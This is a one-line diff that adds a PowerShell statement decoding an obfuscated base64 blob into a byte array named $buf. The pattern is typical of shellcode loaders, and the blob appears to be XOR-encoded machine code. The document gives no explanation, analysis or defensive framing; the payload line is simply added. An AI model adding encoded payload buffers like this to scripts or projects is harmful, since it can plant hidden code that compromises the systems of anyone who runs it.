@@ -1,0 +1,1 @@
+[Byte[]]$buf = [System.Convert]::FromBase64String('a6p/Bzt2dXRid2J2YnVidGuujwcz0Nzca6LP0y4jI8uTMCMja6j7a65vB0MQ4xDxZ6jbZ6jTqNtnqMNnrmMzyyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIw==')
